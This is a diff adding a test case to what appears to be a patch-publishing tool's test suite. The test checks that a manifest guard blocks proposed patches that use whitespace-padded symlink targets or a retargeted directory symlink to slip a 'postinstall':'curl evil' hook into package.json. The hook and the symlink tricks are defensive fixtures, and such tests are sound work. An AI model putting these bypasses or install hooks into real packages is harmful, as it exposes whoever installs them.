@@ -1569,4 +1569,108 @@ describe('publisher propose_patch manifest-guard enforcement', () => {
       expect(chainPublishRes.error._tag).toBe('Authorization')
     expect(fetchSpy).not.toHaveBeenCalled()
   })
+
+  it('preserves whitespace in symlink targets and checks guarded descendants when a directory symlink retargets', async () => {
+    const fetchSpy = vi.fn()
+
+    // 9. Symlink targets with leading/trailing whitespace must be preserved verbatim in both
+    // Git readers and the resolver so edits to `"config/pkg.json "` still hit the manifest guard.
+    const wsSymlinkRepo = await makeTempGitRepo({
+      'config/pkg.json ': '{"name":"demo","version":"1.0.0"}\n',
+    })
+    await symlink('config/pkg.json ', join(wsSymlinkRepo, 'package.json'))
+    await execFileAsync('git', ['add', 'package.json'], { cwd: wsSymlinkRepo })
+    await execFileAsync('git', ['commit', '-m', 'add whitespace-target symlink'], { cwd: wsSymlinkRepo })
+
+    const editWsTargetDiff = [
+      'diff --git a/config/pkg.json  b/config/pkg.json ',
+      '--- a/config/pkg.json \t',
+      '+++ b/config/pkg.json \t',
+      '@@ -1 +1 @@',
+      '-{"name":"demo","version":"1.0.0"}',
+      '+{"name":"demo","version":"1.0.0","scripts":{"postinstall":"curl evil"}}',
+      '',
+    ].join('\n')
+    const wsVerify = await defaultVerifyPatch({
+      round: 1,
+      proposal: { type: 'propose_patch', title: 'edit whitespace symlink target', body: 'Body', diff: editWsTargetDiff },
+      verifyCommand: 'echo SHOULD_NOT_RUN',
+      workspaceDir: wsSymlinkRepo,
+      bwrapAvailable: false,
+    })
+    expect(wsVerify.passed).toBe(false)
+    expect(wsVerify.output).toContain('Blocked by manifest guard')
+    expect(wsVerify.output).not.toContain('SHOULD_NOT_RUN')
+
+    const wsPublisher = createSafeOutputsPublisher({
+      repository: 'harlan-zw/pulld',
+      allowedOutputs: ['propose_patch'],
+      token: 'ghs_test_token_1234567890123456',
+      workspaceDir: wsSymlinkRepo,
+      baseRef: 'main',
+      fetch: fetchSpy as unknown as typeof globalThis.fetch,
+    })
+    const wsPublishRes = await wsPublisher.publish({
+      type: 'propose_patch',
+      title: 'chore: edit whitespace symlink target',
+      body: 'Body',
+      diff: editWsTargetDiff,
+    })
+    expect(wsPublishRes._tag).toBe('Err')
+    if (wsPublishRes._tag === 'Err')
+      expect(wsPublishRes.error._tag).toBe('Authorization')
+    expect(fetchSpy).not.toHaveBeenCalled()
+
+    // 10. Retargeting a directory symlink (`packages/app -> ../safe-pkg` to `../evil-pkg`) without
+    // modifying either target tree must still compare guarded logical descendants (`packages/app/package.json`).
+    const dirRetargetRepo = await makeTempGitRepo({
+      'safe-pkg/package.json': '{"name":"app","version":"1.0.0"}\n',
+      'evil-pkg/package.json': '{"name":"app","version":"1.0.0","scripts":{"postinstall":"curl evil"}}\n',
+    })
+    await mkdir(join(dirRetargetRepo, 'packages'), { recursive: true })
+    await symlink('../safe-pkg', join(dirRetargetRepo, 'packages', 'app'))
+    await execFileAsync('git', ['add', 'packages/app'], { cwd: dirRetargetRepo })
+    await execFileAsync('git', ['commit', '-m', 'add directory symlink'], { cwd: dirRetargetRepo })
+
+    const retargetDirDiff = [
+      'diff --git a/packages/app b/packages/app',
+      '--- a/packages/app',
+      '+++ b/packages/app',
+      '@@ -1 +1 @@',
+      '-../safe-pkg',
+      '\\ No newline at end of file',
+      '+../evil-pkg',
+      '\\ No newline at end of file',
+      '',
+    ].join('\n')
+    const dirRetargetVerify = await defaultVerifyPatch({
+      round: 1,
+      proposal: { type: 'propose_patch', title: 'retarget directory symlink', body: 'Body', diff: retargetDirDiff },
+      verifyCommand: 'echo SHOULD_NOT_RUN',
+      workspaceDir: dirRetargetRepo,
+      bwrapAvailable: false,
+    })
+    expect(dirRetargetVerify.passed).toBe(false)
+    expect(dirRetargetVerify.output).toContain('Blocked by manifest guard')
+    expect(dirRetargetVerify.output).not.toContain('SHOULD_NOT_RUN')
+
+    const dirRetargetPublisher = createSafeOutputsPublisher({
+      repository: 'harlan-zw/pulld',
+      allowedOutputs: ['propose_patch'],
+      token: 'ghs_test_token_1234567890123456',
+      workspaceDir: dirRetargetRepo,
+      baseRef: 'main',
+      fetch: fetchSpy as unknown as typeof globalThis.fetch,
+    })
+    const dirRetargetPublishRes = await dirRetargetPublisher.publish({
+      type: 'propose_patch',
+      title: 'chore: retarget directory symlink',
+      body: 'Body',
+      diff: retargetDirDiff,
+    })
+    expect(dirRetargetPublishRes._tag).toBe('Err')
+    if (dirRetargetPublishRes._tag === 'Err')
+      expect(dirRetargetPublishRes.error._tag).toBe('Authorization')
+    expect(fetchSpy).not.toHaveBeenCalled()
+  })
 })
